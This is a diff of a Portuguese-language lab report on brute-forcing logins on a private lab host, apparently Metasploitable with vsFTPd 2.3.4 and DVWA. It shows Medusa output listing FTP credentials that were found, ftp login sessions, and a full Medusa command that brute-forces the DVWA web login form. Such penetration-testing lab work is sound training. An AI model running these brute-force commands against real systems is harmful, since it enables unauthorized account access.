@@ -151,8 +151,9 @@ cat saida-teste-medusa.txt | grep "ACCOUNT F"\
 2026-12-11 11:23:44 ACCOUNT FOUND: [ftp] Host: 192.168.56.102 User: anonymous Password: anonymous [SUCCESS]\
 2026-12-11 11:23:47 ACCOUNT FOUND: [ftp] Host: 192.168.56.102 User: msfadmin Password: msfadmin [SUCCESS]\
 
-
-ftp 192.168.56.102\
+```bash
+Comando: ftp 192.168.56.102 
+```\
 Connected to 192.168.56.102.\
 220 (vsFTPd 2.3.4)\
 Name (192.168.56.102:tokimara): msfadmin\
@@ -164,7 +165,9 @@ Using binary mode to transfer files.\
 ftp> quit\
 221 Goodbye.\
 
-ftp 192.168.56.102\
+```
+Comando: ftp 192.168.56.102 
+```\
 Connected to 192.168.56.102.\
 220 (vsFTPd 2.3.4)\
 Name (192.168.56.102:tokimara): user\
@@ -176,7 +179,9 @@ Using binary mode to transfer files.\
 ftp> quit\
 221 Goodbye.\
 
-ftp 192.168.56.102\
+```
+Comando: ftp 192.168.56.102 
+```\
 Connected to 192.168.56.102.\
 220 (vsFTPd 2.3.4)\
 Name (192.168.56.102:tokimara): anonymous\
@@ -191,12 +196,12 @@ ftp> quit\
 2. Página de Login WEB (HTTP)
 
 Devido à ocorrência de muitos falsos positivos durante o teste HTTP, este relatório registra apenas a credencial confirmada como válida:\
-
+```
 Comando: medusa -h 192.168.56.102 -U /root/users.txt -P /root/pass.txt -M http \
   -m PAGE:'/dvwa/login.php' \
   -m FORM:'username=^USERS^&password=^PASS^&Login=Login' \
   -m 'FAIL Login Failed' -t 6 -T 50
-
+``` \
 2026-12-11 13:59:51 ACCOUNT FOUND: [http] Host: 192.168.56.102 User: admin Password: password [SUCCESS]\
 
 
